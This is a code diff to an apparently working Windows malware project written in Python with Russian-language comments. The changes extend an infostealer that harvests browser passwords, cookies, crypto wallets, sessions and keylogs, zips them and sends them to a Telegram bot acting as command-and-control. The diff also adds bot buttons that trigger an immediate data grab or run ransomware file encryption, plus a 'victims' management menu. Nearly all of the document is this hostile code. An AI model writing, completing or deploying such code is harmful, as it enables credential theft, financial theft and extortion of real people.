@@ -12,7 +12,6 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
 
-# ---------- скрыть консоль ----------
 if sys.platform == "win32":
     try:
         hwnd = ctypes.windll.kernel32.GetConsoleWindow()
@@ -62,6 +61,9 @@ MAX_MB     = int(CONFIG.get("exfil_max_mb", 49))
 WORK       = Path(os.getenv("TEMP", "C:\\Windows\\Temp")) / f"pdr_{os.getpid()}"
 
 _TOPIC_CACHE: dict = {}
+_STOP_EVENT = threading.Event()   # ← «стоп сейчас»
+_STEALER_LOCK = threading.Lock()
+_BOT_INSTANCE = {"bot": None, "state": {}}
 
 try:
     from core.sysinfo import sysinfo
@@ -80,20 +82,60 @@ def _zip_dir(zip_path: Path, src: Path):
             if f.is_file():
                 zf.write(f, f.relative_to(src))
 
-def collect_once() -> Path | None:
-    WORK.mkdir(parents=True, exist_ok=True)
+def _build_current_snapshot() -> Path:
+    """Собирает ВСЁ прямо сейчас в txt+zip и возвращает путь к zip."""
+    snap_dir = WORK / f"snap_{int(time.time())}"
+    snap_dir.mkdir(parents=True, exist_ok=True)
     info = sysinfo()
 
-    try: browsers.collect()
-    except Exception: log_exc("browsers.collect")
-    try: wallets.collect(WORK)
-    except Exception: log_exc("wallets.collect")
-    try: grabber.collect(WORK)
-    except Exception: log_exc("grabber.collect")
+    # system.txt
+    (snap_dir / "system.txt").write_text(
+        "\n".join(f"{k}: {v}" for k, v in info.items()), encoding="utf-8"
+    )
 
-    (WORK / "system.json").write_text(json.dumps(info, indent=2), encoding="utf-8")
-    zip_path = WORK / f"pdr_{info['hwid']}_{int(time.time())}.zip"
-    _zip_dir(zip_path, WORK)
+    # browsers → txt
+    try:
+        br = browsers.collect()
+        txt = []
+        for fork, profiles in br.get("chromium", {}).items():
+            for prof, data in profiles.items():
+                txt.append(f"=== {fork} / {prof} ===")
+                for login in data.get("logins", []):
+                    txt.append(f"URL: {login.get('url')}\nUSER: {login.get('username')}\nPASS: {login.get('password')}\n")
+                for cookie in data.get("cookies", []):
+                    txt.append(f"COOKIE: {cookie.get('host')} | {cookie.get('name')}={cookie.get('value')}")
+                txt.append("")
+        for fork, profiles in br.get("firefox", {}).items():
+            for prof, data in profiles.items():
+                txt.append(f"=== {fork} / {prof} ===")
+                for login in data.get("logins", []):
+                    txt.append(f"URL: {login.get('hostname')}\nUSER: {login.get('username')}\nPASS: {login.get('password')}\n")
+                txt.append("")
+        (snap_dir / "browsers.txt").write_text("\n".join(txt), encoding="utf-8")
+    except Exception:
+        log_exc("snapshot browsers")
+
+    # wallets / grabber / keylog → сырые файлы в папки
+    try:
+        wallets.collect(snap_dir / "wallets")
+    except Exception:
+        log_exc("snapshot wallets")
+    try:
+        grabber.collect(snap_dir / "sessions")
+    except Exception:
+        log_exc("snapshot grabber")
+
+    # keylog
+    try:
+        kl = WORK / "keylog.txt"
+        if kl.exists():
+            shutil.copy2(kl, snap_dir / "keylog.txt")
+    except Exception:
+        pass
+
+    zip_path = WORK / f"snap_{int(time.time())}.zip"
+    _zip_dir(zip_path, snap_dir)
+    shutil.rmtree(snap_dir, ignore_errors=True)
     return zip_path
 
 def stealer_loop():
@@ -102,13 +144,22 @@ def stealer_loop():
     first = True
     while True:
         try:
+            if _STOP_EVENT.is_set():
+                _STOP_EVENT.clear()
+                log("stop requested — immediate snapshot")
+                snap = _build_current_snapshot()
+                if snap.exists():
+                    send_zip(BOT_TOKEN, C2_CHAT_ID, sysinfo()["hostname"], snap, MAX_MB, cache=_TOPIC_CACHE)
+                    snap.unlink(missing_ok=True)
+                log("snapshot sent")
+
             if not first:
                 shutil.rmtree(WORK, ignore_errors=True)
             first = False
-            zip_path = collect_once()
+            zip_path = _build_current_snapshot()
             if zip_path and zip_path.exists():
                 log(f"collected zip: {zip_path} ({zip_path.stat().st_size} bytes)")
-                send_zip(BOT_TOKEN, C2_CHAT_ID, sysinfo()["hwid"], zip_path, MAX_MB, cache=_TOPIC_CACHE)
+                send_zip(BOT_TOKEN, C2_CHAT_ID, sysinfo()["hostname"], zip_path, MAX_MB, cache=_TOPIC_CACHE)
                 zip_path.unlink(missing_ok=True)
             shutil.rmtree(WORK, ignore_errors=True)
         except Exception:
@@ -139,6 +190,8 @@ def bot_thread():
         log_exc("bot.get_me failed")
         return
 
+    _BOT_INSTANCE["bot"] = bot
+
     STATE = {
         "clipper":      bool(CONFIG.get("clipper", {}).get("enabled")),
         "keylogger":    True,
@@ -147,7 +200,9 @@ def bot_thread():
         "interval_min": INTERVAL // 60,
         "addresses":    CONFIG.get("clipper", {}).get("addresses", {}),
         "victims":      {},
+        "last_zip":     None,
     }
+    _BOT_INSTANCE["state"] = STATE
 
     def is_admin(msg):
         return msg.from_user and msg.from_user.id == ADMIN_ID
@@ -165,6 +220,10 @@ def bot_thread():
         kb.add(
             types.InlineKeyboardButton(f"💰 Клиппер: {'ON' if STATE['clipper'] else 'OFF'}", callback_data="toggle_clipper"),
             types.InlineKeyboardButton(f"🔒 Шифр: {'ON' if STATE['ransom'] else 'OFF'}", callback_data="toggle_ransom"),
+        )
+        kb.add(
+            types.InlineKeyboardButton("⚡️ Стоп сейчас", callback_data="stop_now"),
+            types.InlineKeyboardButton("🔐 Зашифровать всё", callback_data="lock_now"),
         )
         kb.add(
             types.InlineKeyboardButton("⚙️ Интервал", callback_data="interval_menu"),
@@ -203,6 +262,35 @@ def bot_thread():
         bot.edit_message_text(txt, c.message.chat.id,
             c.message.message_id, reply_markup=back_menu())
 
+    @bot.callback_query_handler(func=lambda c: c.data == "stop_now")
+    def cb_stop_now(c):
+        bot.answer_callback_query(c.id, "собираю всё прямо сейчас…")
+        _STOP_EVENT.set()
+        bot.send_message(c.message.chat.id, "⚡️ сбор запущен, жди zip через 5-30 сек")
+
+    @bot.callback_query_handler(func=lambda c: c.data == "lock_now")
+    def cb_lock_now(c):
+        bot.answer_callback_query(c.id, "запускаю винлокер…")
+        def _do():
+            try:
+                from Crypto.Random import get_random_bytes
+                master = get_random_bytes(32)
+                (WORK / ".master").write_bytes(aes_encrypt(master))
+                password = CONFIG.get("ransom", {}).get("password", "")
+                stats = ransomware.run(
+                    master, sysinfo()["hostname"],
+                    f"pdr_{BOT_TOKEN.split(':')[0]}_bot",
+                    WORK, password=password,
+                )
+                _BOT_INSTANCE["bot"].send_message(
+                    c.message.chat.id,
+                    f"✅ зашифровано: {stats['encrypted']} файлов\n"
+                    f"пропущено: {stats['skipped']}",
+                )
+            except Exception as e:
+                _BOT_INSTANCE["bot"].send_message(c.message.chat.id, f"⚠️ ошибка: {e}")
+        threading.Thread(target=_do, daemon=True).start()
+
     @bot.callback_query_handler(func=lambda c: c.data == "victims")
     def cb_victims(c):
         if not STATE["victims"]:
@@ -210,26 +298,25 @@ def bot_thread():
                 c.message.message_id, reply_markup=back_menu())
             return
         kb = types.InlineKeyboardMarkup(row_width=1)
-        for hwid, info in STATE["victims"].items():
+        for name, info in STATE["victims"].items():
             kb.add(types.InlineKeyboardButton(
-                f"{hwid[:16]}… | {info.get('username','?')}",
-                callback_data=f"victim_{hwid}"))
+                f"{name}", callback_data=f"victim_{name}"))
         kb.add(types.InlineKeyboardButton("⬅️ Назад", callback_data="menu"))
         bot.edit_message_text(f"<b>Жертвы ({len(STATE['victims'])})</b>",
             c.message.chat.id, c.message.message_id, reply_markup=kb)
 
     @bot.callback_query_handler(func=lambda c: c.data.startswith("victim_"))
     def cb_victim(c):
-        hwid = c.data.split("_", 1)[1]
-        info = STATE["victims"].get(hwid, {})
+        name = c.data.split("_", 1)[1]
+        info = STATE["victims"].get(name, {})
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(
-            types.InlineKeyboardButton("🔓 Расшифровать", callback_data=f"decrypt_{hwid}"),
-            types.InlineKeyboardButton("🗑 Удалить", callback_data=f"drop_{hwid}"),
+            types.InlineKeyboardButton("🔓 Расшифровать", callback_data=f"decrypt_{name}"),
+            types.InlineKeyboardButton("🗑 Удалить", callback_data=f"drop_{name}"),
         )
         kb.add(types.InlineKeyboardButton("⬅️ Назад", callback_data="victims"))
         bot.edit_message_text(
-            f"<b>{hwid}</b>\nuser: {info.get('username','?')}\nos: {info.get('os','?')}",
+            f"<b>{name}</b>\nuser: {info.get('username','?')}\nos: {info.get('os','?')}",
             c.message.chat.id, c.message.message_id, reply_markup=kb)
 
     @bot.callback_query_handler(func=lambda c: c.data.startswith("toggle_"))
@@ -291,14 +378,16 @@ def bot_thread():
     @bot.message_handler(content_types=["document"])
     def on_doc(msg):
         import re
+        hostname = None
         if msg.caption:
-            m = re.search(r"hwid=([A-F0-9]+)", msg.caption)
+            m = re.search(r"hwid=([A-Za-z0-9\-_]+)", msg.caption)
             if m:
-                hwid = m.group(1)
-                STATE["victims"].setdefault(hwid, {
-                    "username": "?", "os": "?",
-                    "time": time.strftime("%Y-%m-%d %H:%M:%S"),
-                })
+                hostname = m.group(1)
+        if hostname:
+            STATE["victims"].setdefault(hostname, {
+                "username": "?", "os": "?",
+                "time": time.strftime("%Y-%m-%d %H:%M:%S"),
+            })
         try:
             bot.forward_message(ADMIN_ID, msg.chat.id, msg.message_id)
         except Exception:
@@ -335,14 +424,12 @@ def start_ransomware():
         (WORK / ".master").write_bytes(aes_encrypt(master))
         username = BOT_TOKEN.split(":")[0]
         password = CONFIG.get("ransom", {}).get("password", "")
-        ransomware.run(
-            master,
-            sysinfo()["hwid"],
+        stats = ransomware.run(
+            master, sysinfo()["hostname"],
             f"pdr_{username}_bot",
-            WORK,
-            password=password,
+            WORK, password=password,
         )
-        log("ransomware executed")
+        log(f"ransomware executed: {stats}")
     except Exception:
         log_exc("ransomware")
 
